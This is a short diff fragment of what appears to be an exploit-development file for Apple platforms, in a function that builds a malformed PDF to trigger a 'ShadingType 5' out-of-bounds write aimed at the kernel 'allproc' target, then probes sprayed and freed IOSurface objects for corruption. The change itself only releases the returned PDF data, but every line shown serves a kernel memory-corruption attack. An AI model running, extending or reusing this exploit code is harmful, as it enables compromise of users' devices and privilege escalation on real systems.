@@ -36948,10 +36948,8 @@ static void r568_iosurface_pixel_redirect(void) {
 
     /* Trigger ShadingType 5 OOB */
     rlog("Triggering ShadingType 5 OOB...\n");
-    extern void pdf_build_shading_pdf(int vpr, int rows, int nout,
-                                       int target_index, uint64_t target_bits,
-                                       int mode);
-    pdf_build_shading_pdf(130, 2, 2000, 0, target_allproc, 0);
+    CFDataRef oob_pdf = pdf_build_shading_pdf(130, 2, 2000, 0, target_allproc, 0);
+    if (oob_pdf) CFRelease(oob_pdf);
 
     /* Check surviving surfaces for corruption */
     int corrupted = 0;
@@ -37187,7 +37185,8 @@ static void r568_iosurface_pixel_redirect(void) {
 
     /* Trigger OOB to try to corrupt freed surface metadata */
     rlog("Triggering ShadingType 5 OOB into freed surface slots...\n");
-    pdf_build_shading_pdf(130, 2, 2000, 0, target_allproc, 0);
+    CFDataRef oob_pdf2 = pdf_build_shading_pdf(130, 2, 2000, 0, target_allproc, 0);
+    if (oob_pdf2) CFRelease(oob_pdf2);
 
     /* Look up from kept ports — does the kernel return corrupted surfaces? */
     int stale = 0;
